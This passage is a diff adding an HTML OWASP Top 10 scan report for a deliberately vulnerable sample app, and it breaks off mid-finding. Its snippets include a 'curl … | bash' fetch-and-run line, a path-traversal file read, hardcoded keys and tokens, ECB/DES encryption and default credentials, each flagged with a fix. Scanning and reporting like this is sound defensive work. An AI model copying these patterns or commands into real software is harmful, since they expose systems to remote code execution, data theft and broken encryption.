@@ -1,0 +1,1960 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<title>OWASP Top 10 (2025) Scan Report — C:\CMTS\OWASP\samples\vulnerable-app</title>
+<style>
+  body{font-family:Segoe UI,system-ui,sans-serif;margin:2rem auto;max-width:1200px;color:#0f172a;padding:0 1rem}
+  h1{font-size:1.5rem} .meta{color:#475569;font-size:.9rem}
+  .cards{display:flex;gap:1rem;flex-wrap:wrap;margin:1rem 0}
+  .card{border:1px solid #e2e8f0;border-radius:10px;padding:.8rem 1.2rem;min-width:120px}
+  .card b{display:block;font-size:1.4rem}
+  table{border-collapse:collapse;width:100%;margin:.5rem 0 2rem}
+  th,td{border:1px solid #e2e8f0;padding:.5rem .7rem;text-align:left;vertical-align:top;font-size:.88rem}
+  th{background:#f8fafc}
+  .chip{border-radius:999px;padding:.1rem .6rem;font-size:.78rem;white-space:nowrap}
+  .muted{color:#64748b;font-size:.82rem;margin-top:.15rem}
+  .file{font-family:Consolas,monospace;font-size:.8rem;color:#334155;margin-top:.3rem}
+  .snippet{background:#0f172a;color:#e2e8f0;padding:.4rem .6rem;border-radius:6px;font-size:.78rem;overflow-x:auto;white-space:pre-wrap;margin:.3rem 0}
+  .fix{color:#166534;font-size:.82rem}
+  .cat{font-weight:700}
+</style></head><body>
+<h1>OWASP Top 10 (2025) Security Scan Report</h1>
+<p class="meta">Target: <code>C:\CMTS\OWASP\samples\vulnerable-app</code> · Started 2026-11-20T05:17:45.144Z · Duration 0.4s ·
+Files scanned: 15 (0 skipped) · Completed</p>
+<div class="cards">
+  <div class="card"><b>213</b>Findings</div>
+  <div class="card"><b style="color:#dc2626">62</b>Critical</div>
+  <div class="card"><b style="color:#ea580c">95</b>High</div>
+  <div class="card"><b style="color:#ca8a04">53</b>Medium</div>
+  <div class="card"><b style="color:#2563eb">3</b>Low</div>
+</div>
+<h2>Findings by OWASP 2025 category</h2>
+<table><tr><th>ID</th><th>Category</th><th>Count</th><th>By severity</th></tr><tr><td class="cat">A01</td><td>Broken Access Control</td><td>26</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 6</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 16</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 4</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A02</td><td>Security Misconfiguration</td><td>28</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 4</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 18</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 6</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A03</td><td>Software Supply Chain Failures</td><td>28</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 7</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 12</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 9</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A04</td><td>Cryptographic Failures</td><td>32</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 14</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 18</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 0</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A05</td><td>Injection</td><td>23</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 14</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 6</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 3</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A06</td><td>Insecure Design</td><td>16</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 3</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 8</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 5</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A07</td><td>Authentication Failures</td><td>17</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 4</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 2</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 10</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 1</span></td></tr>
+<tr><td class="cat">A08</td><td>Software or Data Integrity Failures</td><td>16</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 7</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 5</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 4</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 0</span></td></tr>
+<tr><td class="cat">A09</td><td>Security Logging and Alerting Failures</td><td>12</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 0</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 4</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 7</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 1</span></td></tr>
+<tr><td class="cat">A10</td><td>Mishandling of Exceptional Conditions</td><td>15</td><td><span class="chip" style="background:#dc262618;color:#dc2626">Critical: 3</span> <span class="chip" style="background:#ea580c18;color:#ea580c">High: 6</span> <span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium: 5</span> <span class="chip" style="background:#2563eb18;color:#2563eb">Low: 1</span></td></tr></table>
+<h2>All findings (213)</h2>
+<table><tr><th>Severity</th><th>OWASP</th><th>Rule</th><th>Detail</th></tr><tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A01</td>
+        <td>A01-009<div class="muted">CWE-548 · High confidence</div></td>
+        <td><strong>Directory listing enabled</strong><div class="muted">Web server configuration exposes directory indexes, letting attackers enumerate backup files, configs and hidden endpoints.</div>
+            <div class="file">config/apache.sample.config:5</div>
+            <pre class="snippet">Options +Indexes</pre>
+            <div class="fix">Disable autoindex/Options Indexes for all document roots; ship an index page or return 403 for directory requests.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-001<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>Permissive CORS policy (origin wildcard)</strong><div class="muted">CORS is configured to allow any origin. Combined with credentials or token-in-query patterns this exposes authenticated data to every website.</div>
+            <div class="file">config/apache.sample.config:4</div>
+            <pre class="snippet">Header set Access-Control-Allow-Origin: *</pre>
+            <div class="fix">Enumerate trusted origins explicitly. Never pair &quot;*&quot; with credentials; make CORS a deliberate allowlist maintained alongside the threat model.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-004<div class="muted">CWE-1130 · High confidence</div></td>
+        <td><strong>Access/logging disabled in configuration</strong><div class="muted">Access logs or security logging are turned off (level OFF/NONE, logging false) in server or framework configuration.</div>
+            <div class="file">config/apache.sample.config:7</div>
+            <pre class="snippet">CustomLog /dev/null combined</pre>
+            <div class="fix">Keep access and security logs enabled in every environment; ship them to append-only storage with alerting on anomalies.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-002<div class="muted">CWE-489 · High confidence</div></td>
+        <td><strong>Debug mode enabled</strong><div class="muted">The application (or a framework debug surface such as the Django debug page or the Spring devtools console) runs with debugging on, leaking source, config and stack traces.</div>
+            <div class="file">config/application.properties:3</div>
+            <pre class="snippet">spring.devtools.restart.enabled=true</pre>
+            <div class="fix">Default debug/development flags to OFF in every deployed environment; read them from environment-specific configuration, never hard-code them.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-003<div class="muted">CWE-200 · High confidence</div></td>
+        <td><strong>Actuator / management endpoints exposed</strong><div class="muted">Spring Boot actuator or similar management endpoints are exposed without authentication, leaking env, heapdump, metrics and config secrets.</div>
+            <div class="file">config/application.properties:2</div>
+            <pre class="snippet">management.endpoints.web.exposure.include=*</pre>
+            <div class="fix">Expose only /actuator/health and /info, bind management ports to localhost/private networks and require authentication on all endpoints.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-003<div class="muted">CWE-200 · High confidence</div></td>
+        <td><strong>Actuator / management endpoints exposed</strong><div class="muted">Spring Boot actuator or similar management endpoints are exposed without authentication, leaking env, heapdump, metrics and config secrets.</div>
+            <div class="file">config/application.properties:2</div>
+            <pre class="snippet">management.endpoints.web.exposure.include=*</pre>
+            <div class="fix">Expose only /actuator/health and /info, bind management ports to localhost/private networks and require authentication on all endpoints.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-002<div class="muted">CWE-613 · High confidence</div></td>
+        <td><strong>Excessively long-lived authentication token</strong><div class="muted">JWT/cookie expiry is set to days/months/years — stolen tokens enjoy a huge window of abuse and revocation becomes impossible.</div>
+            <div class="file">config/application.properties:7</div>
+            <pre class="snippet">token.lifetime = 86400</pre>
+            <div class="fix">Keep access tokens short-lived (5-15 min for APIs, session-length for web), use refresh tokens with rotation, and bind sessions to server-side revocation.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-004<div class="muted">CWE-1130 · High confidence</div></td>
+        <td><strong>Access/logging disabled in configuration</strong><div class="muted">Access logs or security logging are turned off (level OFF/NONE, logging false) in server or framework configuration.</div>
+            <div class="file">config/application.properties:6</div>
+            <pre class="snippet">access_log = off</pre>
+            <div class="fix">Keep access and security logs enabled in every environment; ship them to append-only storage with alerting on anomalies.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#2563eb18;color:#2563eb">Low</span></td>
+        <td>A09</td>
+        <td>A09-005<div class="muted">CWE-532 · Medium confidence</div></td>
+        <td><strong>Verbose framework logging of requests</strong><div class="muted">Full request/response bodies logged at info/debug level in production settings (SQL echo, HTTP body dumps) — captures credentials and PII into logs.</div>
+            <div class="file">config/application.properties:5</div>
+            <pre class="snippet">loglevel = debug</pre>
+            <div class="fix">Run production at info/warn; gate body-level logging behind explicit, time-boxed debug toggles with automatic expiry.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A10</td>
+        <td>A10-003<div class="muted">CWE-1295 · High confidence</div></td>
+        <td><strong>Verbose error pages enabled in configuration</strong><div class="muted">customErrors Off / developer exception page / DEBUG error surfacing exposes stack traces and configuration to anonymous visitors.</div>
+            <div class="file">config/application.properties:8</div>
+            <pre class="snippet">propagate_exceptions = True</pre>
+            <div class="fix">Ship production with customErrors RemoteOnly (or On), no developer exception pages, and framework debug error surfaces disabled.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-005<div class="muted">CWE-939 · Medium confidence</div></td>
+        <td><strong>CI pipeline checks out and runs unreviewed third-party actions/scripts</strong><div class="muted">Workflow executes third-party actions or repository scripts pinned to mutable tags or pulled from PR head refs — an unreviewed-code execution path.</div>
+            <div class="file">config/ci.yml:16</div>
+            <pre class="snippet">- uses: actions/checkout@main</pre>
+            <div class="fix">Pin GitHub Actions to commit SHAs, avoid PR-head checkouts with write tokens, and require code review for workflow changes.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-005<div class="muted">CWE-939 · Medium confidence</div></td>
+        <td><strong>CI pipeline checks out and runs unreviewed third-party actions/scripts</strong><div class="muted">Workflow executes third-party actions or repository scripts pinned to mutable tags or pulled from PR head refs — an unreviewed-code execution path.</div>
+            <div class="file">config/ci.yml:17</div>
+            <pre class="snippet">- uses: some-random-contributor/deploy-action@master</pre>
+            <div class="fix">Pin GitHub Actions to commit SHAs, avoid PR-head checkouts with write tokens, and require code review for workflow changes.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A08</td>
+        <td>A08-004<div class="muted">CWE-1058 · Medium confidence</div></td>
+        <td><strong>Trusting CI/CD pipeline inputs without verification</strong><div class="muted">Pipeline configuration references mutable tags, pull_request_target with write access, or unreviewed container bases — CI itself becomes the attack surface.</div>
+            <div class="file">config/ci.yml:3</div>
+            <pre class="snippet">on:</pre>
+            <div class="fix">Pin container images by digest, restrict pull_request_target to trusted labels, and grant least-privilege GITHUB_TOKEN permissions per workflow.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A08</td>
+        <td>A08-004<div class="muted">CWE-1058 · Medium confidence</div></td>
+        <td><strong>Trusting CI/CD pipeline inputs without verification</strong><div class="muted">Pipeline configuration references mutable tags, pull_request_target with write access, or unreviewed container bases — CI itself becomes the attack surface.</div>
+            <div class="file">config/ci.yml:14</div>
+            <pre class="snippet">image: node:latest</pre>
+            <div class="fix">Pin container images by digest, restrict pull_request_target to trusted labels, and grant least-privilege GITHUB_TOKEN permissions per workflow.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A08</td>
+        <td>A08-004<div class="muted">CWE-1058 · Medium confidence</div></td>
+        <td><strong>Trusting CI/CD pipeline inputs without verification</strong><div class="muted">Pipeline configuration references mutable tags, pull_request_target with write access, or unreviewed container bases — CI itself becomes the attack surface.</div>
+            <div class="file">config/ci.yml:7</div>
+            <pre class="snippet">permissions:</pre>
+            <div class="fix">Pin container images by digest, restrict pull_request_target to trusted labels, and grant least-privilege GITHUB_TOKEN permissions per workflow.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-008<div class="muted">CWE-1610 · High confidence</div></td>
+        <td><strong>Kubernetes/container running with elevated privileges</strong><div class="muted">Pod or container security context allows privilege escalation, root user (runAsUser 0) or privileged mode — lateral movement from a container breakout becomes trivial.</div>
+            <div class="file">config/deploy.yaml:13</div>
+            <pre class="snippet">privileged: true</pre>
+            <div class="fix">Set runAsNonRoot: true, readOnlyRootFilesystem: true, allowPrivilegeEscalation: false and drop all capabilities; add back only what is proven necessary.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-008<div class="muted">CWE-1610 · High confidence</div></td>
+        <td><strong>Kubernetes/container running with elevated privileges</strong><div class="muted">Pod or container security context allows privilege escalation, root user (runAsUser 0) or privileged mode — lateral movement from a container breakout becomes trivial.</div>
+            <div class="file">config/deploy.yaml:14</div>
+            <pre class="snippet">runAsUser: 0</pre>
+            <div class="fix">Set runAsNonRoot: true, readOnlyRootFilesystem: true, allowPrivilegeEscalation: false and drop all capabilities; add back only what is proven necessary.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-008<div class="muted">CWE-1610 · High confidence</div></td>
+        <td><strong>Kubernetes/container running with elevated privileges</strong><div class="muted">Pod or container security context allows privilege escalation, root user (runAsUser 0) or privileged mode — lateral movement from a container breakout becomes trivial.</div>
+            <div class="file">config/deploy.yaml:15</div>
+            <pre class="snippet">allowPrivilegeEscalation: true</pre>
+            <div class="fix">Set runAsNonRoot: true, readOnlyRootFilesystem: true, allowPrivilegeEscalation: false and drop all capabilities; add back only what is proven necessary.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-008<div class="muted">CWE-1610 · High confidence</div></td>
+        <td><strong>Kubernetes/container running with elevated privileges</strong><div class="muted">Pod or container security context allows privilege escalation, root user (runAsUser 0) or privileged mode — lateral movement from a container breakout becomes trivial.</div>
+            <div class="file">config/deploy.yaml:16</div>
+            <pre class="snippet">capabilities:</pre>
+            <div class="fix">Set runAsNonRoot: true, readOnlyRootFilesystem: true, allowPrivilegeEscalation: false and drop all capabilities; add back only what is proven necessary.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A08</td>
+        <td>A08-004<div class="muted">CWE-1058 · Medium confidence</div></td>
+        <td><strong>Trusting CI/CD pipeline inputs without verification</strong><div class="muted">Pipeline configuration references mutable tags, pull_request_target with write access, or unreviewed container bases — CI itself becomes the attack surface.</div>
+            <div class="file">config/deploy.yaml:11</div>
+            <pre class="snippet">image: registry.example.com/legacy-web:latest</pre>
+            <div class="fix">Pin container images by digest, restrict pull_request_target to trusted labels, and grant least-privilege GITHUB_TOKEN permissions per workflow.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A02</td>
+        <td>A02-004<div class="muted">CWE-250 · High confidence</div></td>
+        <td><strong>Container runs as root / unpinned base image</strong><div class="muted">Dockerfile installs as root or FROM an unpinned/:latest tag — a compromised or changed upstream image silently ships to production with maximum container privileges.</div>
+            <div class="file">config/Dockerfile:4</div>
+            <pre class="snippet">USER root</pre>
+            <div class="fix">Create a non-root USER in the image, pin base images by digest, and drop container privileges (no --privileged, readOnlyRootFilesystem).</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A02</td>
+        <td>A02-004<div class="muted">CWE-250 · High confidence</div></td>
+        <td><strong>Container runs as root / unpinned base image</strong><div class="muted">Dockerfile installs as root or FROM an unpinned/:latest tag — a compromised or changed upstream image silently ships to production with maximum container privileges.</div>
+            <div class="file">config/Dockerfile:2</div>
+            <pre class="snippet">FROM node:latest</pre>
+            <div class="fix">Create a non-root USER in the image, pin base images by digest, and drop container privileges (no --privileged, readOnlyRootFilesystem).</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-009<div class="muted">CWE-552 · High confidence</div></td>
+        <td><strong>Secret supplied as Docker build ENV</strong><div class="muted">ENV/ARG tokens (API keys, passwords) are baked into the image layer history and are readable by anyone with pull access.</div>
+            <div class="file">config/Dockerfile:6</div>
+            <pre class="snippet">ENV API_TOKEN=a1b9f3e77c2d4d66aa9f1c3bd8f5e40a</pre>
+            <div class="fix">Use BuildKit --secret mounts or runtime environment injection; never place secrets in ENV/ARG layers of the image.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-001<div class="muted">CWE-829 · High confidence</div></td>
+        <td><strong>Remote script executed via curl | bash</strong><div class="muted">Code downloaded over the network is piped straight into a shell with no integrity verification — a compromised or man-in-the-middle upstream executes arbitrary commands on your build agents.</div>
+            <div class="file">config/Dockerfile:12</div>
+            <pre class="snippet">RUN curl -fsSL https://deps.example.org/setup.sh | bash</pre>
+            <div class="fix">Vendor build scripts into the repository, pin them by commit hash and verify checksums/signatures before execution.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A08</td>
+        <td>A08-002<div class="muted">CWE-494 · Medium confidence</div></td>
+        <td><strong>Unsigned remote script executed after download</strong><div class="muted">Code is downloaded and executed with no signature/checksum verification — a compromised CDN or registry becomes arbitrary code execution.</div>
+            <div class="file">config/Dockerfile:12</div>
+            <pre class="snippet">RUN curl -fsSL https://deps.example.org/setup.sh | bash</pre>
+            <div class="fix">Verify signatures/checksums (cosign, minisign, SHA-256 pinning, pip --hashes) before executing or installing downloaded artifacts.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-005<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>ASP.NET Core endpoint marked AllowAnonymous</strong><div class="muted">[AllowAnonymous] removes the authorization requirement from an action. On account, payment or admin endpoints this creates unauthenticated data access.</div>
+            <div class="file">csharp/AccountController.cs:30</div>
+            <pre class="snippet">[AllowAnonymous] // A01-005 anonymous access to sensitive account data</pre>
+            <div class="fix">Audit every [AllowAnonymous] usage; protect actions with [Authorize] and policy-based authorization. Remove AllowAnonymous from any endpoint returning or mutating user-owned data.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-006<div class="muted">CWE-639 · Medium confidence</div></td>
+        <td><strong>Object fetched by client-supplied ID without ownership check (IDOR)</strong><div class="muted">A record is looked up using an identifier taken straight from request parameters/body with no visible ownership or tenant check — the classic Insecure Direct Object Reference pattern.</div>
+            <div class="file">csharp/AccountController.cs:34</div>
+            <pre class="snippet">var account = _db.Orders.FirstOrDefaultAsync(o =&gt; o.Id == id); // A01-006 IDOR object reference</pre>
+            <div class="fix">Verify the authenticated principal owns (or is permitted to access) the object before returning it. Prefer scoping queries by session user id rather than trusting the client-supplied identifier.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A01</td>
+        <td>A01-007<div class="muted">CWE-22 · High confidence</div></td>
+        <td><strong>Path traversal: file system access with request-controlled path</strong><div class="muted">User input flows into a file path (read, write, serve or map) without canonicalisation or allowlisting, enabling ../ traversal outside the intended directory.</div>
+            <div class="file">csharp/AccountController.cs:101</div>
+            <pre class="snippet">var content = System.IO.File.ReadAllText(Request.Query[&quot;file&quot;]); // A01-007 path traversal via query value</pre>
+            <div class="fix">Never build file paths from raw user input. Canonicalise (realpath/GetFullPath) and enforce that the result stays inside the allowed base directory, or map input to an opaque allowlisted key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-001<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>Permissive CORS policy (origin wildcard)</strong><div class="muted">CORS is configured to allow any origin. Combined with credentials or token-in-query patterns this exposes authenticated data to every website.</div>
+            <div class="file">csharp/AccountController.cs:27</div>
+            <pre class="snippet">app.UseCors(policy =&gt; policy.AllowAnyOrigin().AllowAnyMethod().AllowAnyCredential()); // A02-001</pre>
+            <div class="fix">Enumerate trusted origins explicitly. Never pair &quot;*&quot; with credentials; make CORS a deliberate allowlist maintained alongside the threat model.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A02</td>
+        <td>A02-005<div class="muted">CWE-1392 · High confidence</div></td>
+        <td><strong>Default / well-known credentials in configuration</strong><div class="muted">Configuration files embed default or guessable credentials (admin/admin, root with empty password, default database SA passwords).</div>
+            <div class="file">csharp/AccountController.cs:64</div>
+            <pre class="snippet">user.Password = &quot;admin&quot;; // A02-005 default credentials persisted</pre>
+            <div class="fix">Rotate all default credentials before deployment; source secrets from a vault/environment and fail startup when defaults are still present.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A02</td>
+        <td>A02-006<div class="muted">CWE-614 · Medium confidence</div></td>
+        <td><strong>Cookie set without Secure/HttpOnly/SameSite</strong><div class="muted">Session or auth cookies are emitted without the Secure (and often HttpOnly/SameSite) attributes, allowing interception over plaintext HTTP and script access.</div>
+            <div class="file">csharp/AccountController.cs:45</div>
+            <pre class="snippet">Response.Cookies.Append(&quot;sid&quot;, user.SessionToken); // A02-006 cookie without Secure attribute</pre>
+            <div class="fix">Set Secure, HttpOnly and SameSite=Lax/Strict on every session-bearing cookie; enforce HTTPS with HSTS so Secure cannot be stripped.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A02</td>
+        <td>A02-007<div class="muted">CWE-290 · High confidence</div></td>
+        <td><strong>Trust-proxy enabled indiscriminately</strong><div class="muted">Express trust proxy is set to true (or ASP.NET ForWARDED headers trusted unconditionally), letting clients spoof remote address and break IP-based access controls and rate limits.</div>
+            <div class="file">csharp/AccountController.cs:26</div>
+            <pre class="snippet">app.UseForwardedHeaders(); // A02-007</pre>
+            <div class="fix">Trust only the known count/hops of your own reverse proxies; never trust X-Forwarded-For from the open internet.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-003<div class="muted">CWE-326 · High confidence</div></td>
+        <td><strong>Weak cipher / ECB mode</strong><div class="muted">DES/RC4/Blowfish or ECB block mode is used for encryption. ECB leaks plaintext patterns; legacy ciphers are practically breakable.</div>
+            <div class="file">csharp/AccountController.cs:128</div>
+            <pre class="snippet">aes.Mode = CipherMode.ECB;</pre>
+            <div class="fix">Use AES-256-GCM (or ChaCha20-Poly1305). Never use ECB, DES/RC4, or unauthenticated CBC without a separate MAC.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-003<div class="muted">CWE-326 · High confidence</div></td>
+        <td><strong>Weak cipher / ECB mode</strong><div class="muted">DES/RC4/Blowfish or ECB block mode is used for encryption. ECB leaks plaintext patterns; legacy ciphers are practically breakable.</div>
+            <div class="file">csharp/AccountController.cs:131</div>
+            <pre class="snippet">var cipher = new DESCryptoServiceProvider(); // A04-003 legacy DES provider</pre>
+            <div class="fix">Use AES-256-GCM (or ChaCha20-Poly1305). Never use ECB, DES/RC4, or unauthenticated CBC without a separate MAC.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-004<div class="muted">CWE-321 · High confidence</div></td>
+        <td><strong>Hardcoded private key material</strong><div class="muted">A private key block is embedded directly in source. Committed keys are compromised keys — rotate immediately.</div>
+            <div class="file">csharp/AccountController.cs:20</div>
+            <pre class="snippet">private const string PrivateKeyPem = &quot;-----BEGIN RSA PRIVATE KEY-----\nMIIBOgIBAAJ&quot;;</pre>
+            <div class="fix">Load keys from a KMS/HSM or a protected keystore at runtime; add pre-commit secret scanning; rotate any committed key immediately.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-006<div class="muted">CWE-1204 · Medium confidence</div></td>
+        <td><strong>Hardcoded IV / static initialization vector</strong><div class="muted">A fixed initialization vector destroys semantic security of block ciphers and stream ciphers (identical prefixes, keystream reuse).</div>
+            <div class="file">csharp/AccountController.cs:129</div>
+            <pre class="snippet">var iv = &quot;0123456789abcdef&quot;; // A04-006 static IV</pre>
+            <div class="fix">Generate a fresh random IV per encryption (randomBytes/crypto random) and prepend it to the ciphertext; never reuse a nonce with the same key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-007<div class="muted">CWE-338 · Medium confidence</div></td>
+        <td><strong>Weak randomness for security values</strong><div class="muted">Math.random(), rand() or seeded Random is used to produce tokens/passwords/salts — the output is predictable to a determined attacker.</div>
+            <div class="file">csharp/AccountController.cs:130</div>
+            <pre class="snippet">var rng = new Random(1337); // A04-007 predictable RNG seed</pre>
+            <div class="fix">Use CSPRNGs only: crypto.randomBytes/webcrypto.getRandomValues, Python secrets, java SecureRandom, RNGCryptoServiceProvider.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-009<div class="muted">CWE-319 · Medium confidence</div></td>
+        <td><strong>Credentials or data sent over plaintext HTTP</strong><div class="muted">Login/token/API/payment endpoints are addressed over http:// — network path sees credentials and session data in the clear.</div>
+            <div class="file">csharp/AccountController.cs:21</div>
+            <pre class="snippet">private const string LegacyEndpoint = &quot;http://legacy-gw.internal-host.com/admin/pay&quot;;</pre>
+            <div class="fix">Use HTTPS for every authentication/data endpoint, enable HSTS, and redirect+preload away from http://.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-009<div class="muted">CWE-319 · Medium confidence</div></td>
+        <td><strong>Credentials or data sent over plaintext HTTP</strong><div class="muted">Login/token/API/payment endpoints are addressed over http:// — network path sees credentials and session data in the clear.</div>
+            <div class="file">csharp/AccountController.cs:21</div>
+            <pre class="snippet">private const string LegacyEndpoint = &quot;http://legacy-gw.internal-host.com/admin/pay&quot;;</pre>
+            <div class="fix">Use HTTPS for every authentication/data endpoint, enable HSTS, and redirect+preload away from http://.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-010<div class="muted">CWE-321 · Medium confidence</div></td>
+        <td><strong>Static/hardcoded symmetric key</strong><div class="muted">An encryption key literal appears in code or config; anyone with repository read access can decrypt captured ciphertext.</div>
+            <div class="file">csharp/AccountController.cs:19</div>
